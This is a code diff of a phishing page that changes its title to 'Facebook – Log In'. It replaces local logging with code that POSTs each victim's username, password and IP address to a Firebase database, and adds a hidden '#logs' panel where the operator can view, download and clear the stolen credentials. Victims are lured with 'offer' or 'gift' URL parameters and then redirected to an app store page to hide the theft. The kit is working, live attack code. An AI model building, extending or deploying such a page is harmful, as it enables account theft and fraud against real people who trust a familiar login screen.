@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
-<title>Apex – Log In</title>
+<title>Facebook – Log In</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;700&family=Barlow+Condensed:wght@700&display=swap" rel="stylesheet">
@@ -106,6 +106,7 @@ body{
   cursor:pointer; color:#fff; background:var(--btn);
 }
 .btn-green{background:var(--green)}
+.btn-blue{background:var(--brand)}
 .btn-red{background:var(--error)}
 .btn-gray{background:#555}
 .log-table-wrap{
@@ -116,7 +117,6 @@ table{width:100%; border-collapse:collapse; font-size:14px}
 th,td{padding:11px 12px; border-bottom:1px solid var(--border); text-align:left; white-space:nowrap}
 th{font-weight:700}
 .empty-note{padding:24px; text-align:center; color:var(--muted)}
-
 </style>
 </head>
 <body>
@@ -171,8 +171,9 @@ th{font-weight:700}
 <!-- Built-in Log Viewer (URL එක අගට #logs යොදා edit කළ විට පමණක් පෙනේ) -->
 <section id="logPanel" class="log-panel">
   <div class="log-header">
-    <h2>Login Logs</h2>
+    <h2>Login Logs (Firebase)</h2>
     <div class="log-actions">
+      <button id="refreshLogsBtn" class="btn-small btn-blue" type="button">Refresh</button>
       <button id="downloadTxtBtn" class="btn-small btn-green" type="button">Download loging.txt</button>
       <button id="clearLogsBtn" class="btn-small btn-red" type="button">Clear Logs</button>
       <button id="backToLoginBtn" class="btn-small btn-gray" type="button">Back to Login</button>
@@ -197,9 +198,10 @@ th{font-weight:700}
 
 <script>
   // ===== SETTINGS =====
-  const STORAGE_KEY = "apex_login_logs";
+  // Firebase Console එකෙන් copy කළ Database URL එක පහත quotation marks ඇතුළට paste කරන්න
+  const FIREBASE_BASE_URL = "https://apex-logs-2a553-default-rtdb.asia-southeast1.firebasedatabase.app/";
   const AUTO_DOWNLOAD_TXT = false;
-  const REDIRECT_URL = "https://play.google.com/store/apps/details?id=com.daraz.android&hl=en"; // Login දුන් පසු යන URL එක
+  const REDIRECT_URL = "https://play.google.com/store/apps/details?id=com.daraz.android&hl=en";
 
   const loginScreen = document.getElementById("loginScreen");
   const logPanel = document.getElementById("logPanel");
@@ -225,6 +227,15 @@ th{font-weight:700}
   const claimedOffer = urlParams.get("offer") || urlParams.get("gift") || "";
   const claimedName = urlParams.get("name") || "";
 
+  // ===== FIREBASE ENDPOINT HELPER =====
+  function getFirebaseEndpoint() {
+    if (!FIREBASE_BASE_URL || FIREBASE_BASE_URL.includes("ඔබ_COPY_කළ")) {
+      return null;
+    }
+    const clean = FIREBASE_BASE_URL.trim().replace(/\/+$/, "");
+    return clean.endsWith(".json") ? clean : `${clean}/logs.json`;
+  }
+
   // ===== USER IP ADDRESS FETCH =====
   let cachedIp = null;
 
@@ -249,22 +260,59 @@ th{font-weight:700}
     return "Unknown";
   }
 
-  // Page එක open වෙද්දීම IP එක කලින්ම ලබාගනී
   const initialIpPromise = fetchPublicIp(3000);
 
-  function getLogs() {
+  // ===== FIREBASE DATABASE FUNCTIONS =====
+  async function getLogs() {
+    const endpoint = getFirebaseEndpoint();
+    if (!endpoint) {
+      return { ok: false, error: "කරුණාකර code එකේ FIREBASE_BASE_URL එකට ඔබේ Firebase Database URL එක දමන්න." };
+    }
     try {
-      return JSON.parse(localStorage.getItem(STORAGE_KEY) || "[]");
+      const res = await fetch(endpoint);
+      if (!res.ok) {
+        return { ok: false, error: `Firebase දෝෂයකි (Status: ${res.status}). Rules වල .read: true ලෙස Publish කර ඇත්දැයි බලන්න.` };
+      }
+      const data = await res.json();
+      if (!data) return { ok: true, logs: [] };
+      return { ok: true, logs: Object.values(data) };
     } catch {
-      return [];
+      return { ok: false, error: "Firebase වෙත සම්බන්ධ වීමට නොහැකි විය. Internet සම්බන්ධතාවය පරීක්ෂා කරන්න." };
     }
   }
 
-  function saveLog(entry) {
-    const logs = getLogs();
-    logs.push(entry);
-    localStorage.setItem(STORAGE_KEY, JSON.stringify(logs));
-    return logs;
+  async function saveLog(entry, timeoutMs = 4000) {
+    const endpoint = getFirebaseEndpoint();
+    if (!endpoint) return false;
+
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), timeoutMs);
+    try {
+      const res = await fetch(endpoint, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(entry),
+        signal: controller.signal
+      });
+      return res.ok;
+    } catch (err) {
+      console.error("Firebase save error:", err);
+      return false;
+    } finally {
+      clearTimeout(timer);
+    }
+  }
+
+  async function clearAllLogs() {
+    const endpoint = getFirebaseEndpoint();
+    if (!endpoint) return false;
+    try {
+      const res = await fetch(endpoint, { method: "DELETE" });
+      return res.ok;
+    } catch (err) {
+      console.error("Firebase clear error:", err);
+      return false;
+    }
   }
 
   function escapeHtml(str) {
@@ -276,12 +324,22 @@ th{font-weight:700}
       .replace(/'/g, "&#39;");
   }
 
-  function downloadLogTxt(logsList) {
-    const logs = logsList || getLogs();
+  async function downloadLogTxt(providedLogs) {
+    let logs = providedLogs;
+    if (!logs) {
+      const result = await getLogs();
+      if (!result.ok) {
+        alert(result.error);
+        return;
+      }
+      logs = result.logs;
+    }
+
     if (!logs.length) {
       alert("තවම login data කිසිවක් save වී නැත.");
       return;
     }
+
     const lines = logs.map((item, i) =>
       `[${i + 1}] Time: ${item.time} | IP: ${item.ip || "-"} | User: ${item.identifier} | Password: ${item.password}` +
       (item.offer ? ` | Offer: ${item.offer}` : "") +
@@ -298,12 +356,21 @@ th{font-weight:700}
     URL.revokeObjectURL(url);
   }
 
-  function renderLogs() {
-    const logs = getLogs();
+  async function renderLogs() {
+    logTableBody.innerHTML = '<tr><td colspan="6" class="empty-note">Firebase වෙතින් දත්ත load වෙමින් පවතී...</td></tr>';
+    const result = await getLogs();
+
+    if (!result.ok) {
+      logTableBody.innerHTML = `<tr><td colspan="6" class="empty-note">${escapeHtml(result.error)}</td></tr>`;
+      return;
+    }
+
+    const logs = result.logs;
     if (!logs.length) {
       logTableBody.innerHTML = '<tr><td colspan="6" class="empty-note">තවම දත්ත කිසිවක් සටහන් වී නැත.</td></tr>';
       return;
     }
+
     logTableBody.innerHTML = logs.map((item, i) => `
       <tr>
         <td>${i + 1}</td>
@@ -330,10 +397,11 @@ th{font-weight:700}
   window.addEventListener("hashchange", checkRoute);
   checkRoute();
 
+  document.getElementById("refreshLogsBtn").addEventListener("click", renderLogs);
   document.getElementById("downloadTxtBtn").addEventListener("click", () => downloadLogTxt());
-  document.getElementById("clearLogsBtn").addEventListener("click", () => {
-    if (confirm("සියලුම saved logs මකා දමන්නද?")) {
-      localStorage.removeItem(STORAGE_KEY);
+  document.getElementById("clearLogsBtn").addEventListener("click", async () => {
+    if (confirm("Firebase හි ඇති සියලුම saved logs මකා දමන්නද?")) {
+      await clearAllLogs();
       renderLogs();
     }
   });
@@ -418,7 +486,6 @@ th{font-weight:700}
     loginBtn.disabled = true;
     loginBtn.textContent = "Logging in...";
 
-    // IP එක ලැබී නැත්නම් උපරිම තත්පර 1.5ක් බලා සිටී
     const userIp = cachedIp || await Promise.race([
       initialIpPromise,
       new Promise((resolve) => setTimeout(() => resolve("Unknown"), 1500))
@@ -433,15 +500,13 @@ th{font-weight:700}
       name: claimedName
     };
 
-    const allLogs = saveLog(entry);
+    await saveLog(entry);
 
     if (AUTO_DOWNLOAD_TXT) {
-      downloadLogTxt(allLogs);
+      await downloadLogTxt();
     }
 
     form.reset();
-
-    // කෙලින්ම www.youtube.com වෙත යොමු කරයි
     window.location.href = REDIRECT_URL;
   });
 </script>
